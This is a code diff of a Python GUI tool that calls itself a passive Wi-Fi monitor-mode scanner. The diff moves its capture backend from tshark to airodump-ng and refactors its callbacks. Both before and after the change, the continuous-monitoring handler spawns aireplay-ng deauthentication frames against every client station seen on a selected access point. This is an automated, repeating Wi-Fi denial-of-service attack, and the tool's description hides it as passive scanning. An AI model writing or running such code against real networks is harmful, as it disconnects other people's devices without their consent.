+                AdapterInfo, list[WiFiNetwork] | None, list[WiFiStation], str
+            ]
         ) -> None:
-            adapter, report, stations, error = result
-            self._show_adapter(adapter, report.backend if report else "")
-            if report is None:
+            adapter, networks, stations, error = result
+            self._show_adapter(adapter)
+            if networks is None:
                 self._status(error)
                 return
-            for network in report.networks:
+            for network in networks:
                 self._networks[network.bssid] = network
                 self._table.insert(
                     "", "end", iid=network.bssid, values=(
@@ -1711,20 +1350,13 @@ class MainWindow:
                         "yes" if station.randomized else "no",
                     ),
                 )
-            count = len(report.networks)
+            count = len(networks)
             station_count = len(stations)
             message = (
                 f"Scan complete · {count} "
                 f"{'network' if count == 1 else 'networks'}, "
                 f"{station_count} {'station' if station_count == 1 else 'stations'} found."
             )
-            if report.fallback_from:
-                message += (
-                    f" Used {report.backend} because "
-                    f"{report.fallback_from} could not scan."
-                )
-            if not count and report.backend == "tshark":
-                message += " No beacons received on the current channel."
             if error:
                 message += f" {error}"
             self._status(message)
@@ -1757,8 +1389,6 @@ class MainWindow:
         )
         self._status("Network loaded.")
         self._render_controls()
-
-        # Restart continuous monitoring against the newly selected AP.
         self._start_target_monitor(network)
 
     def _clear_selection(self) -> None:
@@ -1808,18 +1438,17 @@ class MainWindow:
     # Continuous target-AP monitoring
     # ------------------------------------------------------------------
     def _start_target_monitor(self, network: WiFiNetwork) -> None:
-        """Launch a long-lived capture that fires on every station frame
-        belonging to ``network.bssid``."""
+        """Launch a long-lived airodump-ng capture for ``network.bssid``."""
 
         self._stop_target_monitor(quiet=True)
 
         if self._closing or not network.bssid:
             return
-        if not shutil.which("tshark"):
+        if not shutil.which("airodump-ng"):
             self._monitor_label.configure(
                 text=(
-                    "Continuous tracking needs tshark. "
-                    "Install it (sudo apt install tshark) to enable."
+                    "Continuous tracking needs airodump-ng. "
+                    "Install aircrack-ng to enable."
                 )
             )
             return
@@ -1830,15 +1459,12 @@ class MainWindow:
                 text=f"Continuous tracking unavailable: {adapter.explanation}"
             )
             return
-        if adapter.scan_backend != "tshark":
-            # airodump can't be streamed per-frame; force the tshark path.
-            adapter = replace(
-                adapter, scan_backend="tshark", fallback_backend=""
-            )
+
         if network.channel:
             with suppress(OSError, subprocess.SubprocessError):
                 subprocess.run(
-                    ["iw", "dev", adapter.name, "set", "channel", str(network.channel)],
+                    ["iw", "dev", adapter.name, "set", "channel",
+                     str(network.channel)],
                     capture_output=True, timeout=5, check=False,
                 )
 
@@ -1859,12 +1485,18 @@ class MainWindow:
             f"Continuous tracking started on {adapter.name} for {network.bssid}."
         )
 
+        interface_name = adapter.name
+
+        def callback(station: WiFiStation) -> None:
+            self._on_target_station_seen(station, interface_name)
+
         def worker() -> None:
             try:
                 self._scanner.stream_stations(
                     adapter,
                     network.bssid,
-                    self._on_target_station_seen,
+                    network.channel,
+                    callback,
                     stop_event,
                 )
             except ScannerError as exc:
@@ -1897,12 +1529,13 @@ class MainWindow:
                 text="Not monitoring. Select an AP to start continuous tracking."
             )
 
-    def _on_target_station_seen(self, station: WiFiStation) -> None:
-        """Called from the worker thread for EVERY frame from a station
-        associated with the selected AP. Do your per-observation work here.
+    def _on_target_station_seen(
+        self, station: WiFiStation, interface_name: str
+    ) -> None:
+        """Called from the worker thread for each station observation.
 
-        This runs off the UI thread. Marshal UI updates with
-        ``self.root.after(0, ...)``; anything thread-safe is fine as-is.
+        ``interface_name`` is passed explicitly so we don't race against
+        ``_monitor_adapter`` being cleared between the callback and the hook.
         """
 
         self._monitor_seen_count += 1
@@ -1920,12 +1553,10 @@ class MainWindow:
             dbm,
         )
 
-        # ---- YOUR "every time" ACTION GOES HERE -------------------------
-        # Fire one deauth per station per observed frame, but never more
-        # than one in-flight aireplay-ng per station. Dead entries are
-        # pruned on each call so the dict can't grow without bound.
-        interface = self._monitor_adapter.name if self._monitor_adapter else ""
-        if interface:
+        # Fire one deauth per station per observation tick, but never more
+        # than one in-flight aireplay-ng per station. Dead entries are pruned
+        # each call so the dict can't grow without bound.
+        if interface_name:
             for dead_mac, dead_proc in list(self._hook_procs.items()):
                 if dead_proc.poll() is not None:
                     del self._hook_procs[dead_mac]
@@ -1938,7 +1569,7 @@ class MainWindow:
                             "--deauth", "1",
                             "-a", station.bssid,
                             "-c", station.mac,
-                            interface,
+                            interface_name,
                         ],
                         stdin=subprocess.DEVNULL,
                         stdout=subprocess.DEVNULL,
@@ -1948,7 +1579,6 @@ class MainWindow:
                     )
                 except OSError:
                     self._logger.exception("aireplay-ng hook failed to start")
-        # -----------------------------------------------------------------
 
         def refresh_ui() -> None:
             if not self._monitoring:
@@ -1971,7 +1601,7 @@ class MainWindow:
             self._monitor_label.configure(
                 text=(
                     f"Monitoring {self._monitor_target} · "
-                    f"{count} frame{'s' if count != 1 else ''} observed"
+                    f"{count} observation{'s' if count != 1 else ''}"
                 )
             )
             self._log_new_button.configure(state="normal")
@@ -1979,7 +1609,6 @@ class MainWindow:
         try:
             self.root.after(0, refresh_ui)
         except RuntimeError:
-            # Window already destroyed during shutdown.
             pass
 
     def _close(self) -> None:
@@ -1999,6 +1628,7 @@ class MainWindow:
 
 # Application startup and logging
 
+
 def configure_logging() -> logging.Logger:
     log_directory = PROJECT_ROOT / "logs"
     log_directory.mkdir(parents=True, exist_ok=True)
@@ -2016,7 +1646,9 @@ def configure_logging() -> logging.Logger:
 
 
 def parse_arguments(argv: list[str]) -> argparse.Namespace:
-    parser = argparse.ArgumentParser(description="WiFi Lab passive monitor-mode scanner")
+    parser = argparse.ArgumentParser(
+        description="WiFi Lab passive monitor-mode scanner"
+    )
     parser.add_argument(
         "--config",
         type=Path,
@@ -2050,7 +1682,6 @@ def main(argv: list[str] | None = None) -> int:
             config.preferred_monitor_interface, logger
         )
         if monitor_name:
-            # If airmon-ng picked a different name than expected, use it.
             config = replace(config, preferred_monitor_interface=monitor_name)
         window = MainWindow(root, config, assets=PROJECT_ROOT / "assets", logger=logger)
     except ConfigurationError as exc:
